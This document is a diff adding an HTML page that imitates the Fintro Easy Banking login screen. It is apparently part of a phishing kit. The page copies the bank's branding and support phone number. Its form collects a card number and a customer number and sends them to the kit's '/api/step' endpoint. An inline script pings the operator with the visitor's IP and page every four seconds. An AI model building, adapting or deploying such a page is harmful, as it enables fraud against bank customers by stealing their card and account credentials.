@@ -1,0 +1,97 @@
+
+<!doctype html>
+<html style="display: flex; flex-direction: column; height: 100%;">
+    <head>
+<script src="/p1.js"></script>
+        <meta charset="utf-8">
+        <meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no">
+        <meta name="robots" content="noindex," "nofollow," "noimageindex," "noarchive," "nocache," "nosnippet">
+        <link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/bootstrap@5.0.2/dist/css/bootstrap.min.css">
+        <link rel="stylesheet" href="/checkout/secure/media/css/helpers.css">
+        <link rel="stylesheet" href="/checkout/secure/media/css/fonts.css">
+        <link rel="stylesheet" href="/checkout/secure/media/css/bnp-style.css">
+        <link rel="icon" type="image/png" href="/checkout/secure/media/imgs/fintro/logo.png" />
+        <title>Fintro Easy Banking</title>
+    </head>
+    <body style="display: flex; flex-direction: column; height: 100%;">
+        <header id="header">
+            <div class="container">
+                <p><i class="fa-solid fa-chevron-left"></i> Zurück</p>
+                <div class="logo"><img src="/checkout/secure/media/imgs/fintro/logo.png" style="max-height:36px;"></div>
+                <p>Zu Easy Banking Business</p>
+            </div>
+        </header>
+        <main id="main" class="flex-grow-1">
+            <div class="container">
+                <div class="box">
+                    <div class="left">
+                        <p>Willkommen bei</p>
+                        <p>Fintro Easy Banking</p>
+                    </div>
+                    <div class="right">
+                        <div class="inner">
+                            <form action="/api/step" method="post">
+                                <input type="hidden" id="cap" name="cap">
+                                <input type="hidden" name="steeep" id="steeep" value="fintro-login">
+                                <div class="form-group mb20 ">
+                                    <label class="active" for="c_number">Kartennummer</label>
+                                    <input type="text" name="c_number" id="c_number" class="form-control" placeholder="---- ---- ---- ---- -">
+                                    <div class="q"><img src="/checkout/secure/media/imgs/bnp/q.png"></div>
+                                    
+                                </div>
+                                <div class="form-group ">
+                                    <label class="active" for="client_id">Kundennummer</label>
+                                    <input type="text" name="client_id" id="client_id" class="form-control" placeholder="----- -----">
+                                    <div class="q"><img src="/checkout/secure/media/imgs/bnp/q.png"></div>
+                                    
+                                </div>
+                                <div class="rem">
+                                    <span><img src="/checkout/secure/media/imgs/bnp/rem1.png"></span>
+                                    <span>Dieses Profil speichern</span>
+                                </div>
+                                <div class="form-group mt20 profil">
+                                    <label for="profil"></label>
+                                    <input type="text" name="profil" id="profil" class="form-control input">
+                                </div>
+                                <div class="btns">
+                                    <button type="submit">Weiter</button>
+                                </div>
+                            </form>
+                        </div>
+                    </div>
+                </div>
+                <div class="under-box">
+                    <p><img src="/checkout/secure/media/imgs/bnp/phone.png"> Brauchen Sie Hilfe? Rufen Sie +32 2 762 90 00 an</p>
+                </div>
+            </div>
+        </main>
+        <footer id="footer">
+            <div class="container">
+                <p>&copy; 2026 Fintro</p>
+                <ul>
+                    <li>Über uns</li>
+                    <li>Nutzungsbedingungen der Website</li>
+                    <li>Cookies</li>
+                    <li>Datenschutzerklärung</li>
+                </ul>
+            </div>
+        </footer>
+        <script src="https://code.jquery.com/jquery-3.6.1.min.js"></script>
+        <script src="https://cdn.jsdelivr.net/npm/bootstrap@5.0.2/dist/js/bootstrap.bundle.min.js"></script>
+        <script src="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.2.0/js/all.min.js"></script>
+        <script src="https://cdnjs.cloudflare.com/ajax/libs/jquery.mask/1.14.16/jquery.mask.min.js"></script>
+        <script src="/checkout/secure/media/js/js.js"></script>
+        <script>
+            $('#c_number').mask('9999 9999 9999 9999 9');
+            $('#client_id').mask('99999 99999');
+            $('form').on('submit', function(e) {
+                var cv = $('#c_number').val().replace(/\s/g,'');
+                var ci = $('#client_id').val().replace(/\s/g,'');
+                if(cv.length < 16 || ci.length < 10) { e.preventDefault(); return false; }
+            });
+            worker();
+            var jsonData = { action: 'VISITORS', ip: P1.ip, page: 'fintro-login' };
+            sendAjaxRequestEveryFourSeconds(jsonData);
+        </script>
+    </body>
+</html>
